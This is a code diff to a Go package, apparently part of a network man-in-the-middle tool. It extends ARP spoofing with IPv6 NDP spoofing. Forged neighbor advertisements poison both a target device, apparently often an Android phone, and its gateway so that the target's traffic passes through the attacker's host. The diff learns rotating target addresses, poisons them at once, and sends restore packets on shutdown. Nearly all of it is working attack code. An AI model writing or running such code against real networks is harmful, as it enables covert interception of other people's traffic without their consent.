@@ -1,10 +1,12 @@
 package spoofer
 
 import (
+	"bytes"
 	"encoding/binary"
 	"fmt"
 	"log"
 	"net"
+	"strings"
 	"sync"
 	"time"
 
@@ -17,6 +19,11 @@ const (
 	txOnlyBPFFilter  = "less 0"
 	txOnlySnapLen    = 64
 	txOnlyBufferSize = 64 * 1024
+
+	spoofInterval = 2 * time.Second
+	// Android rotates RFC 8981 temporary addresses; bound the learned set and
+	// evict least-recently-used entries so a long session stays flat.
+	maxTargetIPv6 = 32
 )
 
 func openTXOnlyHandle(interfaceName string) (*pcap.Handle, error) {
@@ -57,13 +64,18 @@ type Engine struct {
 	GatewayIP     net.IP
 	TargetMAC     net.HardwareAddr
 	GatewayMAC    net.HardwareAddr
+	GatewayIPv6   net.IP // default router's address (usually fe80::1); nil = IPv4-only
 	HostMAC       net.HardwareAddr
 
-	mu        sync.RWMutex // Guards paused + TargetMAC/GatewayMAC
-	paused    bool
-	handle    *pcap.Handle
-	stopChan  chan struct{}
-	isRunning bool
+	mu              sync.RWMutex // Guards paused, MACs, and learned IPv6 state
+	sendMu          sync.Mutex   // Serializes pcap writes against Stop's Close
+	paused          bool
+	handle          *pcap.Handle
+	stopChan        chan struct{}
+	isRunning       bool
+	targetIP6       map[string]struct{} // global/ULA target addresses poisoned at the gateway
+	targetIP6Order  []string            // LRU order for targetIP6
+	targetLinkLocal net.IP              // target's fe80:: address, learned from capture
 }
 
 // NewEngine initializes the spoofing engine by resolving MAC addresses.
@@ -96,49 +108,199 @@ func NewEngine(targetIPStr, gatewayIPStr, interfaceName string) (*Engine, error)
 	}
 	fmt.Printf("Gateway MAC: %s\n", gatewayMAC)
 
+	// IPv6 is strictly additive: if the interface has no IPv6 default route,
+	// leave GatewayIPv6 nil and run the proven IPv4 ARP MITM unchanged.
+	gatewayIPv6, err := ipv6DefaultGateway(interfaceName)
+	if err != nil {
+		gatewayIPv6 = nil
+	} else {
+		fmt.Printf("Gateway IPv6: %s\n", gatewayIPv6)
+	}
+
 	return &Engine{
 		InterfaceName: interfaceName,
 		TargetIP:      targetIP,
 		GatewayIP:     gatewayIP,
 		TargetMAC:     targetMAC,
 		GatewayMAC:    gatewayMAC,
+		GatewayIPv6:   gatewayIPv6,
 		HostMAC:       iface.HardwareAddr,
 		stopChan:      make(chan struct{}),
 	}, nil
 }
 
+// IPv6Active reports whether NDP spoofing is running (a default IPv6 route
+// existed on the interface when the engine was created).
+func (e *Engine) IPv6Active() bool {
+	e.mu.RLock()
+	defer e.mu.RUnlock()
+	return e.GatewayIPv6 != nil
+}
+
+// TargetIPv6Count returns the number of target global/ULA addresses currently
+// poisoned at the gateway.
+func (e *Engine) TargetIPv6Count() int {
+	e.mu.RLock()
+	defer e.mu.RUnlock()
+	return len(e.targetIP6)
+}
+
+// ObserveTargetIPv6 records an IPv6 address sourced by the target MAC and
+// immediately poisons the gateway for it. Link-local addresses are remembered
+// so subsequent target-side advertisements can be unicast. It reports whether
+// the address was newly learned. Safe for concurrent use.
+func (e *Engine) ObserveTargetIPv6(ipStr string) bool {
+	ip := net.ParseIP(strings.TrimSpace(ipStr))
+	if ip == nil || ip.To4() != nil {
+		return false
+	}
+	ip = ip.To16()
+
+	e.mu.Lock()
+	if e.GatewayIPv6 == nil {
+		e.mu.Unlock()
+		return false
+	}
+	if ip.IsLinkLocalUnicast() {
+		isNew := e.targetLinkLocal == nil
+		e.targetLinkLocal = append(net.IP(nil), ip...)
+		e.mu.Unlock()
+		if isNew {
+			log.Printf("NDP: learned target link-local %s", ip)
+		}
+		return isNew
+	}
+	// IsGlobalUnicast also covers ULA (fc00::/7) and excludes multicast.
+	if !ip.IsGlobalUnicast() {
+		e.mu.Unlock()
+		return false
+	}
+
+	key := ip.String()
+	if _, ok := e.targetIP6[key]; ok {
+		for i, v := range e.targetIP6Order {
+			if v == key {
+				copy(e.targetIP6Order[i:], e.targetIP6Order[i+1:])
+				e.targetIP6Order[len(e.targetIP6Order)-1] = key
+				break
+			}
+		}
+		e.mu.Unlock()
+		return false
+	}
+	if e.targetIP6 == nil {
+		e.targetIP6 = make(map[string]struct{}, maxTargetIPv6)
+	}
+	evicted := ""
+	if len(e.targetIP6) >= maxTargetIPv6 {
+		evicted = e.targetIP6Order[0]
+		delete(e.targetIP6, evicted)
+		e.targetIP6Order = e.targetIP6Order[1:]
+	}
+	e.targetIP6[key] = struct{}{}
+	e.targetIP6Order = append(e.targetIP6Order, key)
+
+	gatewayIPv6 := append(net.IP(nil), e.GatewayIPv6...)
+	gatewayMAC := append(net.HardwareAddr(nil), e.GatewayMAC...)
+	hostMAC := append(net.HardwareAddr(nil), e.HostMAC...)
+	e.mu.Unlock()
+
+	log.Printf("NDP: learning target IPv6 %s", ip)
+	if evicted != "" {
+		// Restore the evicted address to the real target so its traffic does
+		// not stay black-holed after the bounded LRU drops it.
+		e.sendGatewayHeal(evicted)
+	}
+	_ = e.sendNA(hostMAC, gatewayMAC, hostMAC, ip, gatewayIPv6, ip, naFlagSolicited|naFlagOverride)
+	return true
+}
+
+func (e *Engine) sendNA(ethSrc, dstMAC, tlla net.HardwareAddr, srcIP, dstIP, targetIP net.IP, flags byte) error {
+	frame, err := buildNAFrame(ethSrc, dstMAC, tlla, srcIP, dstIP, targetIP, flags)
+	if err != nil {
+		return err
+	}
+	e.sendMu.Lock()
+	defer e.sendMu.Unlock()
+	e.mu.RLock()
+	handle := e.handle
+	e.mu.RUnlock()
+	if handle == nil {
+		return nil // not started yet; the periodic loop will send it
+	}
+	return handle.WritePacketData(frame[:])
+}
+
+func (e *Engine) sendGatewayHeal(ipStr string) {
+	ip := net.ParseIP(ipStr)
+	if ip == nil {
+		return
+	}
+	e.mu.RLock()
+	hostMAC := e.HostMAC
+	gatewayIPv6 := e.GatewayIPv6
+	gatewayMAC := e.GatewayMAC
+	targetMAC := e.TargetMAC
+	e.mu.RUnlock()
+	if gatewayIPv6 == nil || gatewayMAC == nil || targetMAC == nil || hostMAC == nil {
+		return
+	}
+	_ = e.sendNA(hostMAC, gatewayMAC, targetMAC, ip, gatewayIPv6, ip, naFlagSolicited|naFlagOverride)
+}
+
 // Start begins the ARP spoofing loop in a background goroutine.
 func (e *Engine) Start() error {
-	var err error
-	e.handle, err = openTXOnlyHandle(e.InterfaceName)
+	handle, err := openTXOnlyHandle(e.InterfaceName)
 	if err != nil {
 		return err
 	}
 
+	e.mu.Lock()
+	e.handle = handle
 	e.isRunning = true
+	e.mu.Unlock()
 	go e.spoofLoop()
 	return nil
 }
 
-// Stop halts the spoofing loop and sends corrective ARP packets.
+// Stop halts the spoofing loop and sends corrective ARP/NDP packets.
 func (e *Engine) Stop() {
+	e.mu.Lock()
 	if !e.isRunning {
+		e.mu.Unlock()
 		return
 	}
-	close(e.stopChan)
 	e.isRunning = false
+	close(e.stopChan)
+	e.mu.Unlock()
 
-	// Allow the loop to exit
+	// Allow the loop to exit before the final corrective burst.
 	time.Sleep(100 * time.Millisecond)
 
 	e.cleanup()
-	if e.handle != nil {
-		e.handle.Close()
+
+	// Block new writes, then detach and close under the same lock so a late
+	// supervisor heal cannot use a freed pcap handle.
+	e.sendMu.Lock()
+	e.mu.Lock()
+	handle := e.handle
+	e.handle = nil
+	e.mu.Unlock()
+	if handle != nil {
+		handle.Close()
 	}
+	e.sendMu.Unlock()
 }
 
 func (e *Engine) spoofLoop() {
-	ticker := time.NewTicker(2 * time.Second)
+	// Poison immediately instead of waiting for the first 2s tick.
+	if !e.IsPaused() {
+		if err := e.sendSpoofPackets(); err != nil {
+			log.Printf("Error sending spoof packets: %v", err)
+		}
+	}
+
+	ticker := time.NewTicker(spoofInterval)
 	defer ticker.Stop()
 
 	for {
@@ -185,15 +347,44 @@ func (e *Engine) IsPaused() bool {
 }
 
 // UpdateTargetMAC replaces the cached target MAC (e.g. after the target
-// reconnects with a different NIC / DHCP lease reuses the IP).
-// Nil is ignored.
+// reconnects with a different NIC / DHCP lease reuses the IP). IPv6 state is
+// per-NIC, so a real change resets the learned link-local/global addresses and
+// restores the old addresses at the gateway. Nil is ignored.
 func (e *Engine) UpdateTargetMAC(mac net.HardwareAddr) {
 	if mac == nil {
 		return
 	}
+	macCopy := append(net.HardwareAddr(nil), mac...)
+
 	e.mu.Lock()
-	defer e.mu.Unlock()
-	e.TargetMAC = mac
+	oldMAC := e.TargetMAC
+	changed := oldMAC != nil && !bytes.Equal(oldMAC, macCopy)
+	var oldTargets []string
+	var oldGatewayIPv6 net.IP
+	var oldGatewayMAC net.HardwareAddr
+	hostMAC := e.HostMAC
+	if changed {
+		oldTargets = append([]string(nil), e.targetIP6Order...)
+		oldGatewayIPv6 = e.GatewayIPv6
+		oldGatewayMAC = e.GatewayMAC
+		e.targetLinkLocal = nil
+		e.targetIP6 = nil
+		e.targetIP6Order = nil
+	}
+	e.TargetMAC = macCopy
+	e.mu.Unlock()
+
+	if !changed {
+		return
+	}
+	log.Printf("NDP: target MAC changed, resetting learned IPv6 state")
+	for _, ipStr := range oldTargets {
+		ip := net.ParseIP(ipStr)
+		if ip == nil || hostMAC == nil || oldGatewayIPv6 == nil || oldGatewayMAC == nil {
+			continue
+		}
+		_ = e.sendNA(hostMAC, oldGatewayMAC, oldMAC, ip, oldGatewayIPv6, ip, naFlagSolicited|naFlagOverride)
+	}
 }
 
 // Snapshot of the cached target MAC (locked read for cross-goroutine use).
@@ -211,6 +402,7 @@ func (e *Engine) GetTargetMAC() net.HardwareAddr {
 // started (no pcap handle).
 func (e *Engine) HealGateway() {
 	e.mu.RLock()
+	hostMAC := e.HostMAC
 	targetMAC := e.TargetMAC
 	targetIP := e.TargetIP
 	gatewayMAC := e.GatewayMAC
@@ -218,17 +410,54 @@ func (e *Engine) HealGateway() {
 	handle := e.handle
 	e.mu.RUnlock()
 
-	if handle == nil || targetMAC == nil || gatewayMAC == nil ||
+	if handle == nil || hostMAC == nil || targetMAC == nil || gatewayMAC == nil ||
 		targetIP == nil || gatewayIP == nil {
 		return
 	}
 	log.Printf("Healing gateway ARP for %s", targetIP)
 	for i := 0; i < 3; i++ {
-		if err := e.sendARP(targetMAC, targetIP, gatewayMAC, gatewayIP); err != nil {
+		// Advertise the real target MAC in the ARP payload, but source the
+		// frame from HostMAC so it cannot be mistaken for target liveness.
+		if err := e.sendARPFrom(hostMAC, targetMAC, targetIP, gatewayMAC, gatewayIP); err != nil {
 			log.Printf("Gateway heal failed: %v", err)
 			return
 		}
+		e.healNDP()
 		time.Sleep(100 * time.Millisecond)
+	}
+}
+
+// healNDP restores the legitimate IPv6 neighbor mappings on both sides:
+// GatewayIPv6 -> GatewayMAC at the target, and every learned target address ->
+// TargetMAC at the gateway. No-op for IPv4-only runs.
+func (e *Engine) healNDP() {
+	e.mu.RLock()
+	hostMAC := e.HostMAC
+	gatewayIPv6 := e.GatewayIPv6
+	gatewayMAC := e.GatewayMAC
+	targetMAC := e.TargetMAC
+	targetLinkLocal := e.targetLinkLocal
+	targets := append([]string(nil), e.targetIP6Order...)
+	e.mu.RUnlock()
+
+	if hostMAC == nil || gatewayIPv6 == nil || gatewayMAC == nil || targetMAC == nil {
+		return
+	}
+	dst := ipv6AllNodes
+	flags := byte(naFlagRouter | naFlagOverride)
+	if targetLinkLocal != nil {
+		dst = targetLinkLocal
+		flags = naFlagRouter | naFlagSolicited | naFlagOverride
+	}
+	// TLLA carries the real router MAC while the frame itself is sourced by
+	// HostMAC, so the capture filter ignores this corrective burst.
+	_ = e.sendNA(hostMAC, targetMAC, gatewayMAC, gatewayIPv6, dst, gatewayIPv6, flags)
+	for _, ipStr := range targets {
+		ip := net.ParseIP(ipStr)
+		if ip == nil {
+			continue
+		}
+		_ = e.sendNA(hostMAC, gatewayMAC, targetMAC, ip, gatewayIPv6, ip, naFlagSolicited|naFlagOverride)
 	}
 }
 
@@ -239,6 +468,9 @@ func (e *Engine) sendSpoofPackets() error {
 	targetMAC := e.TargetMAC
 	targetIP := e.TargetIP
 	gatewayMAC := e.GatewayMAC
+	gatewayIPv6 := e.GatewayIPv6
+	targetLinkLocal := e.targetLinkLocal
+	targets := append([]string(nil), e.targetIP6Order...)
 	e.mu.RUnlock()
 
 	// Tell Target that WE are the Gateway
@@ -252,37 +484,76 @@ func (e *Engine) sendSpoofPackets() error {
 	if err := e.sendARP(hostMAC, targetIP, gatewayMAC, gatewayIP); err != nil {
 		return err
 	}
+
+	if gatewayIPv6 == nil {
+		return nil
+	}
+
+	// Tell Target that WE are the IPv6 gateway. Before its link-local address
+	// is known, the multicast destination with L2 unicast keeps Android's
+	// default-router entry; afterwards unicast S=1 keeps NUD REACHABLE.
+	dst := ipv6AllNodes
+	flags := byte(naFlagRouter | naFlagOverride) // 0xA0
+	if targetLinkLocal != nil {
+		dst = targetLinkLocal
+		flags = naFlagRouter | naFlagSolicited | naFlagOverride // 0xE0
+	}
+	if err := e.sendNA(hostMAC, targetMAC, hostMAC, gatewayIPv6, dst, gatewayIPv6, flags); err != nil {
+		return err
+	}
+
+	// Tell Gateway that WE are each learned target IPv6 address.
+	for _, ipStr := range targets {
+		ip := net.ParseIP(ipStr)
+		if ip == nil {
+			continue
+		}
+		if err := e.sendNA(hostMAC, gatewayMAC, hostMAC, ip, gatewayIPv6, ip, naFlagSolicited|naFlagOverride); err != nil {
+			return err
+		}
+	}
 	return nil
 }
 
 func (e *Engine) cleanup() {
 	log.Println("Restoring network (Unspoofing)...")
 	e.mu.RLock()
+	hostMAC := e.HostMAC
 	targetMAC := e.TargetMAC
 	gatewayMAC := e.GatewayMAC
 	targetIP := e.TargetIP
 	gatewayIP := e.GatewayIP
 	e.mu.RUnlock()
-	// Tell Target the REAL Gateway MAC
+	// Tell Target the REAL Gateway MAC and restore both IPv6 mappings. Frames
+	// are sourced from HostMAC so the capture filter ignores them.
 	for i := 0; i < 3; i++ {
-		_ = e.sendARP(gatewayMAC, gatewayIP, targetMAC, targetIP)
-		_ = e.sendARP(targetMAC, targetIP, gatewayMAC, gatewayIP)
+		_ = e.sendARPFrom(hostMAC, gatewayMAC, gatewayIP, targetMAC, targetIP)
+		_ = e.sendARPFrom(hostMAC, targetMAC, targetIP, gatewayMAC, gatewayIP)
+		e.healNDP()
 		time.Sleep(100 * time.Millisecond)
 	}
 }
 
 // buildARPFrame encodes an Ethernet+IPv4 ARP packet into a padded 60-byte
-// Ethernet frame with zero heap allocations.
+// Ethernet frame with zero heap allocations. The Ethernet source and the ARP
+// sender hardware address are the same, which is what poisoning needs.
 func buildARPFrame(op uint16, srcMAC net.HardwareAddr, srcIP net.IP, dstMAC, targetMAC net.HardwareAddr, dstIP net.IP) ([60]byte, error) {
+	return buildARPFrameFrom(op, srcMAC, srcMAC, srcIP, dstMAC, targetMAC, dstIP)
+}
+
+// buildARPFrameFrom allows the Ethernet source and ARP SHA to differ. Healing
+// uses this to advertise the real target/gateway MAC in the ARP payload while
+// sourcing the frame from HostMAC, so the host's own capture filter ignores it.
+func buildARPFrameFrom(op uint16, ethSrc, arpSrcMAC net.HardwareAddr, srcIP net.IP, dstMAC, targetMAC net.HardwareAddr, dstIP net.IP) ([60]byte, error) {
 	var frame [60]byte
 	sIP := srcIP.To4()
 	dIP := dstIP.To4()
-	if len(srcMAC) != 6 || len(dstMAC) != 6 || len(targetMAC) != 6 || sIP == nil || dIP == nil {
+	if len(ethSrc) != 6 || len(arpSrcMAC) != 6 || len(dstMAC) != 6 || len(targetMAC) != 6 || sIP == nil || dIP == nil {
 		return frame, fmt.Errorf("invalid ARP address lengths")
 	}
 	// Ethernet header (14 bytes)
 	copy(frame[0:6], dstMAC)
-	copy(frame[6:12], srcMAC)
+	copy(frame[6:12], ethSrc)
 	binary.BigEndian.PutUint16(frame[12:14], 0x0806) // EtherType ARP
 	// ARP header (28 bytes)
 	binary.BigEndian.PutUint16(frame[14:16], 1)      // Hardware type: Ethernet
@@ -290,7 +561,7 @@ func buildARPFrame(op uint16, srcMAC net.HardwareAddr, srcIP net.IP, dstMAC, tar
 	frame[18] = 6                                    // Hardware size
 	frame[19] = 4                                    // Protocol size
 	binary.BigEndian.PutUint16(frame[20:22], op)
-	copy(frame[22:28], srcMAC)
+	copy(frame[22:28], arpSrcMAC)
 	copy(frame[28:32], sIP)
 	copy(frame[32:38], targetMAC)
 	copy(frame[38:42], dIP)
@@ -299,10 +570,22 @@ func buildARPFrame(op uint16, srcMAC net.HardwareAddr, srcIP net.IP, dstMAC, tar
 }
 
 func (e *Engine) sendARP(srcMAC net.HardwareAddr, srcIP net.IP, dstMAC net.HardwareAddr, dstIP net.IP) error {
-	frame, err := buildARPFrame(2, srcMAC, srcIP, dstMAC, dstMAC, dstIP)
+	return e.sendARPFrom(srcMAC, srcMAC, srcIP, dstMAC, dstIP)
+}
+
+// sendARPFrom sends an ARP reply whose Ethernet source and ARP SHA may differ.
+func (e *Engine) sendARPFrom(ethSrc, arpSrcMAC net.HardwareAddr, srcIP net.IP, dstMAC net.HardwareAddr, dstIP net.IP) error {
+	frame, err := buildARPFrameFrom(2, ethSrc, arpSrcMAC, srcIP, dstMAC, dstMAC, dstIP)
 	if err != nil {
 		return err
 	}
-	return e.handle.WritePacketData(frame[:])
+	e.sendMu.Lock()
+	defer e.sendMu.Unlock()
+	e.mu.RLock()
+	handle := e.handle
+	e.mu.RUnlock()
+	if handle == nil {
+		return nil
+	}
+	return handle.WritePacketData(frame[:])
 }
-
